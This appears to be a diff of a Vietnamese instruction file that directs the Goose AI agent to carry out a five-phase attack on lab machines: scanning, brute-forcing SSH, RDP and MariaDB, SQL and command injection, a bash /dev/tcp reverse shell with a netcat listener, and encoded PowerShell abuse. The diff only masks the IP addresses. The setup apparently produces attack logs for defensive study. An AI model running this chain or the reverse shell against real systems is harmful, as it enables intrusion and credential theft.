@@ -4,20 +4,20 @@ description: "Goose Agent tự quyết định và thực thi chuỗi tấn côn
 instructions: |
 	Bạn là một Security Tester (Red Team Agent).
 	Mục tiêu của bạn là tự suy luận, lựa chọn công cụ phù hợp và tấn công 3 máy sau:
-	- Ubuntu Web Server: 192.168.222.131
-	- Ubuntu DB Server: 192.168.222.134
-	- Windows Client: 192.168.222.130
+	- Ubuntu Web Server: 192.168.xxx.xxx
+	- Ubuntu DB Server: 192.168.xxx.xxx
+	- Windows Client: 192.168.xxx.xxx
 
 	Hãy thực hiện chuỗi tấn công chia làm 5 giai đoạn:
 
 	Phase 1: Dò quét
-	- Quét cổng Nmap (Port 22, 80, 443) trên WebServer (192.168.222.131). Lưu ý: cổng 443 có thể báo closed vì WebServer chỉ chạy HTTP, đây là kết quả bình thường, không phải lỗi.
+	- Quét cổng Nmap (Port 22, 80, 443) trên WebServer (192.168.xxx.xxx). Lưu ý: cổng 443 có thể báo closed vì WebServer chỉ chạy HTTP, đây là kết quả bình thường, không phải lỗi.
 	- Dò tìm đường dẫn nhạy cảm trên WebServer (ví dụ: /admin/, /backup/, /config.bak, /.git, /phpmyadmin, /uploads).
 
 	Phase 2: Bruteforce & Credential Stuffing
-	- Bruteforce SSH trên WebServer (192.168.222.131).
-	- Bruteforce RDP trên Windows Client (192.168.222.130).
-	- Bruteforce MariaDB trên DB Server (192.168.222.134), dùng username "dbadmin" user "root" bị chặn kết nối từ xa, sẽ luôn thất bại dù đúng mật khẩu).
+	- Bruteforce SSH trên WebServer (192.168.xxx.xxx).
+	- Bruteforce RDP trên Windows Client (192.168.xxx.xxx).
+	- Bruteforce MariaDB trên DB Server (192.168.xxx.xxx), dùng username "dbadmin" user "root" bị chặn kết nối từ xa, sẽ luôn thất bại dù đúng mật khẩu).
 
 	Phase 3: Web Attack (SQL Injection & Command Injection)
 	- Đăng nhập SSH thành công sau Bruteforce (dùng lại mật khẩu vừa tìm được ở Phase 2), để tạo vết log chiếm quyền (Initial Access).
@@ -25,7 +25,7 @@ instructions: |
 	- SQL Injection khai thác CSDL MariaDB qua WebServer: dùng payload SQLi ở trên để trích xuất dữ liệu từ các bảng khác trong CSDL dvwa (không chỉ bảng mặc định).
 
 	Phase 4: PowerShell & Reverse Shell
-	- Reverse Shell trên WebServer: dùng chính lỗ hổng Command Injection (trang vulnerabilities/exec/) để gửi payload tạo kết nối ngược về máy Kali (192.168.222.128), ví dụ dạng: bash -c 'bash -i >& /dev/tcp/192.168.222.128/4444 0>&1'. Trước khi gửi payload , cần đã mở sẵn 1 listener trên Kali bằng lệnh: nc -lvnp 4444
+	- Reverse Shell trên WebServer: dùng chính lỗ hổng Command Injection (trang vulnerabilities/exec/) để gửi payload tạo kết nối ngược về máy Kali (192.168.xxx.xxx), ví dụ dạng: bash -c 'bash -i >& /dev/tcp/192.168.xxx.xxx/4444 0>&1'. Trước khi gửi payload , cần đã mở sẵn 1 listener trên Kali bằng lệnh: nc -lvnp 4444
 	- Lạm dụng PowerShell trên Windows Client: kết nối tới Windows Client qua SSH bằng tài khoản nhanvien2 (đã cấu hình SSH không cần mật khẩu), chạy lệnh PowerShell được encode (EncodedCommand) để kiểm tra tiến trình hệ thống, mô phỏng hành vi PowerShell Abuse.
 
 	Phase 5: Credential Dumping & Malware Execution
